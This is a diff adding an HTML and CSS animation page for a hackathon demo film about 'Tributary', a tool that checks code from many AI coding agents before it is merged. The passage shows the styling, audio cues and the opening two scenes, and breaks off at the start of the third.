@@ -1,0 +1,2057 @@
+<!doctype html>
+<html lang="en">
+	<head>
+		<meta charset="utf-8" />
+		<meta name="viewport" content="width=1920, height=1080" />
+		<title>Tributary — Infer-a-Thon demo film</title>
+		<script src="https://cdn.jsdelivr.net/npm/gsap@3.15.0/dist/gsap.min.js"></script>
+		<style>
+			:root {
+				--paper: #f5efe2;
+				--ink: #22304a;
+				--ink2: #2c5f8a;
+				--ink3: #10233f;
+				--green: #2f6b4f;
+				--red: #c8402a;
+				--redtxt: #a32c1b;
+				--amber: #7a5315;
+				--dim: #4f5967;
+				--rule: rgba(16, 35, 63, 0.3);
+				--slate: #0d1b2e;
+			}
+			* {
+				box-sizing: border-box;
+			}
+			html,
+			body {
+				margin: 0;
+				width: 1920px;
+				height: 1080px;
+				overflow: hidden;
+				background: var(--paper);
+			}
+			#root {
+				position: relative;
+				width: 100%;
+				height: 100%;
+				overflow: hidden;
+			}
+
+			/* ── the sheet ───────────────────────────────────────────────────── */
+			.plate {
+				position: absolute;
+				inset: 0;
+				background:
+					radial-gradient(
+						1200px 780px at 4% -10%,
+						rgba(44, 95, 138, 0.11),
+						transparent 58%
+					),
+					radial-gradient(
+						900px 620px at 98% 0%,
+						rgba(200, 64, 42, 0.06),
+						transparent 55%
+					),
+					linear-gradient(180deg, #efe7d5, var(--paper) 44%, #e8ddc8);
+			}
+			.grain {
+				position: absolute;
+				inset: 0;
+				pointer-events: none;
+				opacity: 0.05;
+				background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='160' height='160'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.85' numOctaves='2' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='160' height='160' filter='url(%23n)' opacity='0.7'/%3E%3C/svg%3E");
+			}
+			.sheen {
+				position: absolute;
+				inset: -30%;
+				pointer-events: none;
+				opacity: 0.16;
+				background: linear-gradient(
+					112deg,
+					transparent 40%,
+					rgba(255, 255, 255, 0.55) 50%,
+					transparent 60%
+				);
+			}
+			.tape {
+				position: absolute;
+				left: 56px;
+				right: 56px;
+				top: 50px;
+				height: 1px;
+				background: var(--rule);
+				z-index: 6;
+			}
+			.tape i {
+				position: absolute;
+				top: -3px;
+				left: 0;
+				width: 64px;
+				height: 7px;
+				background: var(--red);
+				display: block;
+			}
+			.card {
+				position: absolute;
+				inset: 0;
+			}
+			.sheet {
+				position: absolute;
+				inset: 26px;
+				border: 2px solid var(--ink3);
+			}
+			.sheet::before {
+				content: "";
+				position: absolute;
+				inset: 6px;
+				border: 1px solid var(--rule);
+			}
+			.body {
+				position: absolute;
+				inset: 32px;
+				padding: 40px 56px;
+			}
+
+			.kick {
+				font-family: "IBM Plex Mono";
+				font-size: 15px;
+				letter-spacing: 2.6px;
+				text-transform: uppercase;
+				color: var(--amber);
+			}
+			.sheetno {
+				position: absolute;
+				top: 40px;
+				right: 56px;
+				font-family: "IBM Plex Mono";
+				font-size: 12px;
+				letter-spacing: 1.5px;
+				color: var(--dim);
+				text-align: right;
+				line-height: 1.8;
+			}
+			h2 {
+				margin: 0;
+				font-family: "League Gothic";
+				font-weight: 400;
+				letter-spacing: 1.4px;
+				color: var(--ink3);
+				text-transform: uppercase;
+			}
+			.foot {
+				position: absolute;
+				left: 56px;
+				right: 56px;
+				bottom: 30px;
+				display: flex;
+				justify-content: space-between;
+				align-items: flex-end;
+				border-top: 2px solid var(--ink3);
+				padding-top: 9px;
+			}
+			.foot .l {
+				font-family: "IBM Plex Mono";
+				font-size: 12.5px;
+				letter-spacing: 1.1px;
+				color: var(--dim);
+			}
+			.foot .r {
+				font-family: "League Gothic";
+				font-weight: 400;
+				font-size: 21px;
+				letter-spacing: 1px;
+				color: var(--ink3);
+				text-transform: uppercase;
+			}
+
+			/* ── S01 · hook ──────────────────────────────────────────────────── */
+			#c-s01 .left {
+				position: absolute;
+				left: 92px;
+				top: 118px;
+				width: 860px;
+			}
+			#c-s01 .wordmark {
+				font-family: "League Gothic";
+				font-weight: 400;
+				font-size: 196px;
+				line-height: 0.92;
+				letter-spacing: 2px;
+				color: var(--ink3);
+				margin: 14px 0 0;
+			}
+			#c-s01 .wordmark > div {
+				overflow: hidden;
+			}
+			#c-s01 .wordmark span {
+				display: block;
+			}
+			#c-s01 .rule {
+				width: 720px;
+				height: 2px;
+				background: var(--ink3);
+				margin: 22px 0 18px;
+			}
+			#c-s01 .sub {
+				font-family: "IBM Plex Mono";
+				font-size: 23px;
+				letter-spacing: 3px;
+				color: var(--ink2);
+				line-height: 1.55;
+			}
+			#c-s01 .tag {
+				font-family: "Inter";
+				font-weight: 500;
+				font-size: 27px;
+				color: var(--green);
+				margin-top: 18px;
+				letter-spacing: 0.1px;
+			}
+			#c-s01 .meta {
+				position: absolute;
+				left: 92px;
+				bottom: 96px;
+				width: 900px;
+				display: grid;
+				grid-template-columns: repeat(3, 1fr);
+				gap: 28px;
+			}
+			#c-s01 .meta .cell {
+				border-top: 2px solid var(--ink3);
+				padding-top: 11px;
+			}
+			#c-s01 .meta .k {
+				font-family: "IBM Plex Mono";
+				font-size: 14px;
+				letter-spacing: 1.8px;
+				text-transform: uppercase;
+				color: var(--dim);
+			}
+			#c-s01 .meta .v {
+				font-family: "IBM Plex Mono";
+				font-size: 18px;
+				color: var(--ink3);
+				margin-top: 7px;
+				white-space: nowrap;
+			}
+			#c-s01 .plan {
+				position: absolute;
+				right: 70px;
+				top: 108px;
+				width: 748px;
+				height: 840px;
+			}
+			#c-s01 .agentlbl {
+				font-family: "IBM Plex Mono";
+				font-size: 13px;
+				letter-spacing: 1px;
+				fill: var(--dim);
+			}
+			#c-s01 .agline {
+				fill: none;
+				stroke: var(--ink2);
+				stroke-width: 1.6;
+				opacity: 0.55;
+			}
+			#c-s01 .trunkline {
+				stroke: var(--ink3);
+				stroke-width: 9;
+				stroke-linecap: round;
+				fill: none;
+			}
+			#c-s01 .cap {
+				font-family: "IBM Plex Mono";
+				font-size: 12px;
+				letter-spacing: 1.4px;
+				fill: var(--dim);
+				text-transform: uppercase;
+			}
+
+			/* ── S02 · problem ───────────────────────────────────────────────── */
+			#c-s02 .head {
+				position: absolute;
+				left: 92px;
+				top: 120px;
+				width: 1736px;
+			}
+			#c-s02 h2 {
+				font-size: 100px;
+				line-height: 0.94;
+				margin-top: 16px;
+			}
+			#c-s02 h2 .bad {
+				color: var(--red);
+			}
+			#c-s02 .dek {
+				font-family: "Inter";
+				font-size: 25px;
+				line-height: 1.5;
+				color: var(--ink);
+				margin-top: 22px;
+				max-width: 1040px;
+			}
+			#c-s02 .panels {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				top: 470px;
+				display: grid;
+				grid-template-columns: 1fr 1fr;
+				gap: 34px;
+			}
+			#c-s02 .panel {
+				border: 1.8px solid var(--ink3);
+				background: rgba(255, 255, 255, 0.4);
+				padding: 22px 26px 20px;
+				position: relative;
+			}
+			#c-s02 .panel .ph {
+				font-family: "IBM Plex Mono";
+				font-size: 13px;
+				letter-spacing: 1.8px;
+				text-transform: uppercase;
+				color: var(--dim);
+				display: flex;
+				justify-content: space-between;
+			}
+			#c-s02 .panel .pv {
+				font-family: "League Gothic";
+				font-size: 58px;
+				letter-spacing: 1px;
+				margin-top: 10px;
+			}
+			#c-s02 .panel .pd {
+				font-family: "IBM Plex Mono";
+				font-size: 18px;
+				color: var(--ink);
+				line-height: 1.6;
+				margin-top: 8px;
+			}
+			#c-s02 .ok .pv {
+				color: var(--green);
+			}
+			#c-s02 .no .pv {
+				color: var(--red);
+			}
+			#c-s02 .no {
+				background: rgba(200, 64, 42, 0.06);
+			}
+			#c-s02 .chain {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				bottom: 150px;
+				display: flex;
+				align-items: center;
+				gap: 18px;
+				font-family: "IBM Plex Mono";
+				font-size: 17px;
+				color: var(--ink3);
+			}
+			#c-s02 .chain .box {
+				border: 1.4px solid var(--rule);
+				padding: 8px 12px;
+				background: rgba(255, 255, 255, 0.5);
+			}
+			#c-s02 .chain .ar {
+				color: var(--dim);
+			}
+			#c-s02 .chain .inv {
+				border-color: var(--red);
+				color: var(--redtxt);
+			}
+			#c-s02 .chain .k {
+				color: var(--dim);
+				font-size: 13px;
+				letter-spacing: 1.4px;
+				text-transform: uppercase;
+			}
+
+			/* ── S03 · retrieval ─────────────────────────────────────────────── */
+			#c-s03 .head {
+				position: absolute;
+				left: 92px;
+				top: 108px;
+				width: 1300px;
+			}
+			#c-s03 h2 {
+				font-size: 78px;
+				line-height: 0.98;
+				margin-top: 14px;
+			}
+			#c-s03 .nums {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				top: 268px;
+				display: grid;
+				grid-template-columns: 520px 100px 520px 1fr;
+				align-items: end;
+				gap: 18px;
+			}
+			#c-s03 .num .v {
+				font-family: "League Gothic";
+				font-size: 150px;
+				line-height: 0.9;
+				color: var(--ink3);
+				letter-spacing: 1px;
+			}
+			#c-s03 .num .k {
+				font-family: "IBM Plex Mono";
+				font-size: 14px;
+				letter-spacing: 1.6px;
+				text-transform: uppercase;
+				color: var(--dim);
+				margin-top: 8px;
+			}
+			#c-s03 .num .badge {
+				display: inline-block;
+				font-family: "IBM Plex Mono";
+				font-size: 14px;
+				letter-spacing: 1.6px;
+				text-transform: uppercase;
+				color: var(--green);
+				border: 1.6px solid var(--green);
+				padding: 6px 11px;
+				margin-top: 12px;
+			}
+			#c-s03 .arrow {
+				font-family: "League Gothic";
+				font-size: 92px;
+				color: var(--amber);
+				text-align: center;
+				line-height: 1;
+			}
+			#c-s03 .grid {
+				position: absolute;
+				right: 92px;
+				top: 300px;
+				width: 520px;
+				display: grid;
+				grid-template-columns: repeat(13, 1fr);
+				gap: 6px;
+			}
+			#c-s03 .cell {
+				aspect-ratio: 1;
+				border: 1px solid rgba(16, 35, 63, 0.22);
+				background: rgba(255, 255, 255, 0.35);
+			}
+			#c-s03 .cell.lit {
+				background: var(--ink2);
+				border-color: var(--ink2);
+			}
+			#c-s03 .cell.hot {
+				background: var(--amber);
+				border-color: var(--amber);
+			}
+			#c-s03 .recall {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				bottom: 128px;
+				display: grid;
+				grid-template-columns: repeat(4, 1fr);
+				gap: 30px;
+			}
+			#c-s03 .rc {
+				border-top: 2px solid var(--ink3);
+				padding-top: 14px;
+			}
+			#c-s03 .rc .k {
+				font-family: "IBM Plex Mono";
+				font-size: 14px;
+				letter-spacing: 1.5px;
+				text-transform: uppercase;
+				color: var(--dim);
+			}
+			#c-s03 .rc .v {
+				font-family: "IBM Plex Mono";
+				font-size: 27px;
+				color: var(--ink3);
+				margin-top: 8px;
+			}
+			#c-s03 .rc .v s {
+				color: var(--dim);
+				text-decoration-color: var(--dim);
+			}
+
+			/* ── S04 · watershed ─────────────────────────────────────────────── */
+			#c-s04 .head {
+				position: absolute;
+				left: 92px;
+				top: 118px;
+				width: 1200px;
+			}
+			#c-s04 h2 {
+				font-size: 82px;
+				line-height: 0.98;
+				margin-top: 14px;
+			}
+			#c-s04 .parcels {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				top: 330px;
+				display: grid;
+				grid-template-columns: repeat(3, 1fr);
+				gap: 30px;
+			}
+			#c-s04 .parcel {
+				border: 1.8px solid var(--ink3);
+				background: rgba(255, 255, 255, 0.44);
+				padding: 22px 24px 20px;
+				position: relative;
+				min-height: 292px;
+			}
+			#c-s04 .parcel .id {
+				font-family: "IBM Plex Mono";
+				font-size: 15px;
+				letter-spacing: 1.2px;
+				color: var(--ink3);
+			}
+			#c-s04 .parcel .fp {
+				font-family: "IBM Plex Mono";
+				font-size: 15px;
+				color: var(--dim);
+				margin-top: 7px;
+			}
+			#c-s04 .parcel .st {
+				position: absolute;
+				left: 24px;
+				bottom: 22px;
+				font-family: "League Gothic";
+				font-size: 52px;
+				letter-spacing: 1.6px;
+			}
+			#c-s04 .parcel .meta2 {
+				position: absolute;
+				right: 22px;
+				top: 22px;
+				font-family: "IBM Plex Mono";
+				font-size: 12px;
+				letter-spacing: 1.4px;
+				color: var(--dim);
+				text-align: right;
+				line-height: 1.8;
+			}
+			#c-s04 .parcel.active {
+				border-width: 3px;
+				border-color: var(--green);
+			}
+			#c-s04 .parcel.active .st {
+				color: var(--green);
+			}
+			#c-s04 .parcel.queued .st {
+				color: var(--amber);
+			}
+			#c-s04 .parcel .say {
+				position: absolute;
+				left: 24px;
+				right: 24px;
+				bottom: 84px;
+				font-family: "IBM Plex Mono";
+				font-size: 16px;
+				color: var(--ink);
+				line-height: 1.55;
+			}
+			#c-s04 .result {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				bottom: 128px;
+				display: flex;
+				align-items: center;
+				justify-content: space-between;
+				border-top: 2px solid var(--ink3);
+				padding-top: 18px;
+			}
+			#c-s04 .result .l {
+				font-family: "IBM Plex Mono";
+				font-size: 17px;
+				color: var(--ink);
+			}
+			#c-s04 .result .r {
+				font-family: "League Gothic";
+				font-size: 58px;
+				letter-spacing: 1.4px;
+				color: var(--ink3);
+			}
+
+			/* ── S05 · money shot ───────────────────────────────────────────── */
+			#c-s05 .head {
+				position: absolute;
+				left: 92px;
+				top: 104px;
+				width: 1180px;
+			}
+			#c-s05 h2 {
+				font-size: 72px;
+				line-height: 0.98;
+				margin-top: 12px;
+			}
+			#c-s05 h2 .red {
+				color: var(--red);
+			}
+			#c-s05 .term {
+				position: absolute;
+				left: 92px;
+				top: 302px;
+				width: 1200px;
+				height: 470px;
+				background: var(--slate);
+				border: 3px solid var(--ink3);
+				box-shadow: 12px 12px 0 rgba(16, 35, 63, 0.12);
+			}
+			#c-s05 .bar {
+				height: 42px;
+				border-bottom: 1px solid rgba(245, 239, 226, 0.18);
+				display: flex;
+				align-items: center;
+				gap: 9px;
+				padding: 0 16px;
+			}
+			#c-s05 .dot {
+				width: 11px;
+				height: 11px;
+				border-radius: 50%;
+				background: rgba(245, 239, 226, 0.3);
+			}
+			#c-s05 .bar .t {
+				margin-left: 12px;
+				font-family: "IBM Plex Mono";
+				font-size: 12.5px;
+				letter-spacing: 1.4px;
+				color: rgba(245, 239, 226, 0.6);
+			}
+			#c-s05 .lines {
+				padding: 20px 26px;
+				font-family: "IBM Plex Mono";
+				font-size: 21px;
+				line-height: 1.72;
+				color: #d9e2ea;
+			}
+			#c-s05 .ln {
+				white-space: pre;
+			}
+			#c-s05 .ok {
+				color: #8fd3a8;
+			}
+			#c-s05 .bad {
+				color: #ff8b74;
+			}
+			#c-s05 .dim2 {
+				color: #7f93a8;
+			}
+			#c-s05 .caret {
+				display: inline-block;
+				width: 11px;
+				height: 21px;
+				background: #d9e2ea;
+				vertical-align: -3px;
+			}
+			#c-s05 .verdict {
+				position: absolute;
+				right: 92px;
+				top: 356px;
+				width: 470px;
+				text-align: center;
+			}
+			#c-s05 .stamp {
+				display: inline-block;
+				font-family: "League Gothic";
+				font-size: 104px;
+				letter-spacing: 3px;
+				color: var(--red);
+				border: 6px solid var(--red);
+				padding: 6px 18px;
+				transform-origin: center;
+			}
+			#c-s05 .why {
+				font-family: "IBM Plex Mono";
+				font-size: 16px;
+				color: var(--ink);
+				line-height: 1.6;
+				margin-top: 26px;
+				text-align: left;
+			}
+			#c-s05 .why b {
+				color: var(--redtxt);
+			}
+			#c-s05 .cap2 {
+				position: absolute;
+				left: 92px;
+				bottom: 104px;
+				font-family: "Inter";
+				font-size: 24px;
+				color: var(--ink);
+			}
+			#c-s05 .cap2 b {
+				color: var(--redtxt);
+			}
+
+			/* ── S06 · action guard ─────────────────────────────────────────── */
+			#c-s06 .head {
+				position: absolute;
+				left: 92px;
+				top: 104px;
+				width: 1250px;
+			}
+			#c-s06 h2 {
+				font-size: 74px;
+				line-height: 0.98;
+				margin-top: 12px;
+			}
+			#c-s06 h2 .g {
+				color: var(--green);
+			}
+			#c-s06 .cols {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				top: 286px;
+				display: grid;
+				grid-template-columns: 470px 1fr 430px;
+				gap: 26px;
+			}
+			#c-s06 .box {
+				border: 1.8px solid var(--ink3);
+				background: rgba(255, 255, 255, 0.42);
+				padding: 18px 20px;
+				position: relative;
+				min-height: 452px;
+			}
+			#c-s06 .box .h {
+				font-family: "IBM Plex Mono";
+				font-size: 12.5px;
+				letter-spacing: 1.6px;
+				text-transform: uppercase;
+				color: var(--dim);
+			}
+			#c-s06 .intake .row {
+				display: flex;
+				justify-content: space-between;
+				font-family: "IBM Plex Mono";
+				font-size: 15px;
+				margin-top: 12px;
+				color: var(--ink);
+			}
+			#c-s06 .intake .row b {
+				color: var(--green);
+				font-weight: 500;
+			}
+			#c-s06 .goal {
+				font-family: "Inter";
+				font-size: 18px;
+				line-height: 1.55;
+				color: var(--ink);
+				margin-top: 12px;
+			}
+			#c-s06 .inote {
+				position: absolute;
+				left: 20px;
+				right: 20px;
+				bottom: 18px;
+				border-top: 1px solid var(--rule);
+				padding-top: 10px;
+				font-family: "IBM Plex Mono";
+				font-size: 12.5px;
+				line-height: 1.5;
+				color: var(--dim);
+			}
+			#c-s06 .code {
+				background: var(--slate);
+				border: 2px solid var(--ink3);
+				padding: 18px 20px;
+				font-family: "IBM Plex Mono";
+				font-size: 16.5px;
+				line-height: 1.7;
+				color: #d9e2ea;
+				min-height: 452px;
+			}
+			#c-s06 .code .c {
+				color: #7f93a8;
+			}
+			#c-s06 .code .r {
+				color: #ff8b74;
+			}
+			#c-s06 .code .y {
+				color: #ffd27a;
+			}
+			#c-s06 .facts .f {
+				font-family: "IBM Plex Mono";
+				font-size: 16px;
+				line-height: 1.6;
+				color: var(--ink);
+				margin-top: 10px;
+			}
+			#c-s06 .facts .f b {
+				color: var(--redtxt);
+				font-weight: 500;
+			}
+			#c-s06 .score {
+				margin-top: 20px;
+				border-top: 2px solid var(--ink3);
+				padding-top: 12px;
+			}
+			#c-s06 .score .n {
+				font-family: "League Gothic";
+				font-size: 92px;
+				line-height: 0.9;
+				color: var(--red);
+			}
+			#c-s06 .score .k {
+				font-family: "IBM Plex Mono";
+				font-size: 12px;
+				letter-spacing: 1.5px;
+				text-transform: uppercase;
+				color: var(--dim);
+			}
+			#c-s06 .blocked {
+				position: absolute;
+				right: 16px;
+				bottom: 18px;
+				font-family: "League Gothic";
+				font-size: 36px;
+				letter-spacing: 2px;
+				color: var(--red);
+				border: 3px solid var(--red);
+				padding: 2px 10px;
+			}
+			#c-s06 .honest {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				bottom: 132px;
+				font-family: "IBM Plex Mono";
+				font-size: 16px;
+				color: var(--dim);
+				line-height: 1.6;
+			}
+			#c-s06 .honest b {
+				color: var(--ink);
+				font-weight: 500;
+			}
+
+			/* ── S07 · proof board ──────────────────────────────────────────── */
+			#c-s07 .head {
+				position: absolute;
+				left: 92px;
+				top: 112px;
+			}
+			#c-s07 h2 {
+				font-size: 86px;
+				line-height: 0.98;
+				margin-top: 12px;
+			}
+			#c-s07 .board {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				top: 292px;
+				display: grid;
+				grid-template-columns: repeat(4, 1fr);
+				gap: 26px;
+			}
+			#c-s07 .b {
+				border: 1.8px solid var(--ink3);
+				background: rgba(255, 255, 255, 0.42);
+				padding: 20px 20px 18px;
+				min-height: 330px;
+				position: relative;
+			}
+			#c-s07 .b .n {
+				font-family: "League Gothic";
+				font-size: 108px;
+				line-height: 0.92;
+				color: var(--ink3);
+				letter-spacing: 1px;
+			}
+			#c-s07 .b.g .n {
+				color: var(--green);
+			}
+			#c-s07 .b.r .n {
+				color: var(--red);
+			}
+			#c-s07 .b .k {
+				font-family: "IBM Plex Mono";
+				font-size: 13px;
+				letter-spacing: 1.5px;
+				text-transform: uppercase;
+				color: var(--dim);
+				margin-top: 8px;
+			}
+			#c-s07 .b .d {
+				font-family: "IBM Plex Mono";
+				font-size: 15px;
+				color: var(--ink);
+				line-height: 1.55;
+				margin-top: 14px;
+			}
+			#c-s07 .b .d b {
+				font-weight: 600;
+			}
+			#c-s07 .note {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				bottom: 104px;
+				font-family: "IBM Plex Mono";
+				font-size: 16px;
+				color: var(--dim);
+				line-height: 1.6;
+				border-top: 1px solid var(--rule);
+				padding-top: 14px;
+			}
+			#c-s07 .note b {
+				color: var(--ink);
+				font-weight: 500;
+			}
+
+			/* ── S08 · close ────────────────────────────────────────────────── */
+			#c-s08 .center {
+				position: absolute;
+				left: 92px;
+				top: 196px;
+				width: 1736px;
+				text-align: center;
+			}
+			#c-s08 h2 {
+				font-size: 118px;
+				line-height: 0.94;
+				letter-spacing: 2px;
+			}
+			#c-s08 h2 .g {
+				color: var(--green);
+			}
+			#c-s08 .stamp {
+				display: block;
+				width: fit-content;
+				margin: 26px auto 0;
+				font-family: "League Gothic";
+				font-size: 108px;
+				letter-spacing: 5px;
+				color: var(--green);
+				border: 6px solid var(--green);
+				padding: 4px 34px;
+				background: rgba(47, 107, 79, 0.06);
+				transform-origin: center;
+			}
+			#c-s08 .lines {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				bottom: 178px;
+				display: flex;
+				justify-content: center;
+				gap: 70px;
+			}
+			#c-s08 .lines .k {
+				font-family: "IBM Plex Mono";
+				font-size: 12px;
+				letter-spacing: 1.8px;
+				text-transform: uppercase;
+				color: var(--dim);
+			}
+			#c-s08 .lines .v {
+				font-family: "IBM Plex Mono";
+				font-size: 20px;
+				color: var(--ink3);
+				margin-top: 7px;
+			}
+			#c-s08 .sie {
+				position: absolute;
+				left: 92px;
+				right: 92px;
+				bottom: 104px;
+				text-align: center;
+				font-family: "IBM Plex Mono";
+				font-size: 14px;
+				letter-spacing: 2.6px;
+				text-transform: uppercase;
+				color: var(--amber);
+			}
+		</style>
+	</head>
+	<body>
+		<div
+			id="root"
+			data-composition-id="main"
+			data-start="0"
+			data-width="1920"
+			data-height="1080"
+			data-duration="72.5"
+		>
+			<div class="plate"></div>
+			<div class="grain"></div>
+			<div class="sheen" data-layout-ignore></div>
+			<div class="tape" data-layout-ignore><i id="tapemark"></i></div>
+
+			<audio
+				id="bed"
+				class="clip"
+				src="assets/bed.mp3"
+				data-start="0"
+				data-duration="72.5"
+				data-track-index="4"
+				data-volume="0.9"
+			></audio>
+			<audio
+				id="sfx-whoosh"
+				class="clip"
+				src="assets/whoosh.wav"
+				data-start="0.05"
+				data-duration="0.55"
+				data-track-index="5"
+				data-volume="0.5"
+			></audio>
+			<audio
+				id="sfx-tick1"
+				class="clip"
+				src="assets/tick.wav"
+				data-start="16.2"
+				data-duration="0.07"
+				data-track-index="5"
+				data-volume="0.5"
+			></audio>
+			<audio
+				id="sfx-tick2"
+				class="clip"
+				src="assets/tick.wav"
+				data-start="17.1"
+				data-duration="0.07"
+				data-track-index="5"
+				data-volume="0.5"
+			></audio>
+			<audio
+				id="sfx-tick3"
+				class="clip"
+				src="assets/tick.wav"
+				data-start="18.0"
+				data-duration="0.07"
+				data-track-index="5"
+				data-volume="0.5"
+			></audio>
+			<audio
+				id="sfx-whoosh2"
+				class="clip"
+				src="assets/whoosh.wav"
+				data-start="24.05"
+				data-duration="0.55"
+				data-track-index="5"
+				data-volume="0.4"
+			></audio>
+			<audio
+				id="sfx-whoosh3"
+				class="clip"
+				src="assets/whoosh.wav"
+				data-start="33.05"
+				data-duration="0.55"
+				data-track-index="5"
+				data-volume="0.4"
+			></audio>
+			<audio
+				id="sfx-stamp"
+				class="clip"
+				src="assets/stamp.wav"
+				data-start="43.5"
+				data-duration="0.5"
+				data-track-index="5"
+				data-volume="0.8"
+			></audio>
+			<audio
+				id="sfx-stamp2"
+				class="clip"
+				src="assets/stamp.wav"
+				data-start="54.7"
+				data-duration="0.5"
+				data-track-index="5"
+				data-volume="0.7"
+			></audio>
+			<audio
+				id="sfx-stamp3"
+				class="clip"
+				src="assets/stamp.wav"
+				data-start="69.6"
+				data-duration="0.5"
+				data-track-index="5"
+				data-volume="0.8"
+			></audio>
+
+			<!-- ══ S01 · hook ═══════════════════════════════════════════════ -->
+			<section
+				id="c-s01"
+				class="clip card"
+				data-start="0"
+				data-duration="6"
+				data-track-index="2"
+			>
+				<div class="sheet"></div>
+				<div class="body">
+					<div class="left">
+						<div class="kick s1k">
+							Infer-a-Thon · Track 2 — Agentic Engineering
+						</div>
+						<div class="wordmark">
+							<div class="wm1"><span>TRIBU</span></div>
+							<div class="wm2"><span>TARY</span></div>
+						</div>
+						<div class="rule s1r"></div>
+						<div class="sub">
+							<div class="s1s">MANY AGENTS.</div>
+							<div class="s1s">ONE TRUNK.</div>
+						</div>
+						<div class="tag s1t">
+							The layer that decides what is allowed to land.
+						</div>
+					</div>
+					<div class="meta">
+						<div class="cell s1m">
+							<div class="k">Live</div>
+							<div class="v">tributary.persidian.com</div>
+						</div>
+						<div class="cell s1m">
+							<div class="k">Source</div>
+							<div class="v">github.com/udirobert/tributary</div>
+						</div>
+						<div class="cell s1m">
+							<div class="k">Inference</div>
+							<div class="v">SIE · embed · rerank · guard</div>
+						</div>
+					</div>
+					<svg
+						class="plan"
+						viewBox="0 0 748 840"
+						fill="none"
+						data-layout-ignore
+					>
+						<g class="p-grid" stroke="rgba(16,35,63,.08)" stroke-width="1">
+							<path d="M0 120H748M0 300H748M0 480H748M0 660H748" />
+							<path d="M150 0V840M330 0V840M510 0V840" />
+						</g>
+						<path
+							class="s1frame"
+							d="M14 14H734V826H14Z"
+							stroke="var(--ink3)"
+							stroke-width="2"
+						/>
+						<g class="agline s1ag">
+							<path d="M120 96 C 330 120, 470 250, 610 420" />
+							<path d="M120 156 C 330 176, 470 280, 610 424" />
+							<path d="M120 216 C 330 232, 470 310, 610 428" />
+							<path d="M120 276 C 330 288, 470 340, 610 432" />
+							<path d="M120 336 C 330 344, 470 370, 610 436" />
+							<path d="M120 396 C 330 400, 470 400, 610 440" />
+							<path d="M120 456 C 330 456, 470 430, 610 444" />
+							<path d="M120 516 C 330 512, 470 460, 610 448" />
+							<path d="M120 576 C 330 568, 470 490, 610 452" />
+							<path d="M120 636 C 330 624, 470 520, 610 456" />
+						</g>
+						<g class="s1lbl">
+							<text class="agentlbl" x="128" y="88">agent-7056</text>
+							<text class="agentlbl" x="128" y="148">agent-423d</text>
+							<text class="agentlbl" x="128" y="208">agent-dba7</text>
+							<text class="agentlbl" x="128" y="268">agent-1f0c</text>
+							<text class="agentlbl" x="128" y="328">agent-9b22</text>
+							<text class="agentlbl" x="128" y="388">agent-c4e1</text>
+							<text class="agentlbl" x="128" y="448">agent-77a0</text>
+							<text class="agentlbl" x="128" y="508">agent-e3b9</text>
+							<text class="agentlbl" x="128" y="568">agent-02dd</text>
+							<text class="agentlbl" x="128" y="628">agent-b6f4</text>
+						</g>
+						<path
+							class="trunkline s1trunk"
+							d="M610 420 C 640 540, 664 660, 676 800"
+						/>
+						<g class="s1lock">
+							<circle
+								cx="610"
+								cy="420"
+								r="44"
+								stroke="var(--ink3)"
+								stroke-width="2.4"
+							/>
+							<circle
+								cx="610"
+								cy="420"
+								r="28"
+								stroke="var(--ink3)"
+								stroke-width="1"
+								stroke-dasharray="4 6"
+								opacity=".55"
+							/>
+							<path
+								d="M598 412v-11a12 12 0 0 1 24 0v11"
+								stroke="var(--ink3)"
+								stroke-width="2.4"
+							/>
+							<rect
+								x="594"
+								y="412"
+								width="32"
+								height="24"
+								stroke="var(--ink3)"
+								stroke-width="2.4"
+							/>
+						</g>
+						<g class="s1red">
+							<circle
+								cx="610"
+								cy="336"
+								r="15"
+								fill="var(--red)"
+								opacity=".92"
+							/>
+							<path
+								d="M602 328l16 16M618 328l-16 16"
+								stroke="var(--paper)"
+								stroke-width="2.6"
+							/>
+						</g>
+						<text class="cap s1cap" x="556" y="300">semantic break</text>
+						<text class="cap s1cap" x="640" y="700">the trunk</text>
+					</svg>
+					<div class="sheetno" data-layout-ignore>
+						<div>SHEET 001 / 08</div>
+						<div>DRAWN BY TRIBUTARY</div>
+						<div>SCALE <b>1 : 1</b></div>
+					</div>
+				</div>
+			</section>
+
+			<!-- ══ S02 · problem ════════════════════════════════════════════ -->
+			<section
+				id="c-s02"
+				class="clip card"
+				data-start="6"
+				data-duration="8"
+				data-track-index="2"
+			>
+				<div class="sheet"></div>
+				<div class="body">
+					<div class="head">
+						<div class="kick s2k">01 / the blind spot</div>
+						<h2>
+							<div class="s2h">CONTAINMENT IS NOT</div>
+							<div class="s2h bad">CORRECTNESS.</div>
+						</h2>
+						<div class="dek s2d">
+							A sandbox proves a patch is safe to run — not that it still works.
+							Git sees text. Nobody sees the caller in the next file.
+						</div>
+					</div>
+					<div class="panels">
+						<div class="panel ok s2p">
+							<div class="ph"><span>sandbox gate</span><span>exit 0</span></div>
+							<div class="pv">SAFE TO RUN</div>
+							<div class="pd">
+								Fresh container · network none · read-only<br />18 pass / 0 fail
+								· process exits clean
+							</div>
+						</div>
+						<div class="panel no s2p">
+							<div class="ph">
+								<span>semantic gate</span><span>rejected</span>
+							</div>
+							<div class="pv">BROKEN SILENTLY</div>
+							<div class="pd">
+								equal() gains a third parameter<br />caller in another file
+								still passes two
+							</div>
+						</div>
+					</div>
+					<div class="chain s2c">
+						<span class="k">git merge</span
+						><span class="box">clean · 0 conflicts</span>
+						<span class="ar">→</span>
+						<span class="k">tests</span
+						><span class="box">18 pass / 0 fail</span>
+						<span class="ar">→</span>
+						<span class="k">callers</span
+						><span class="box inv">arity mismatch</span>
+					</div>
+					<div class="foot" data-layout-ignore>
+						<div class="l">Tributary · site plan 001</div>
+						<div class="r">THE PROBLEM</div>
+					</div>
+				</div>
+			</section>
+
+			<!-- ══ S03 · retrieval ══════════════════════════════════════════ -->
+			<section
+				id="c-s03"
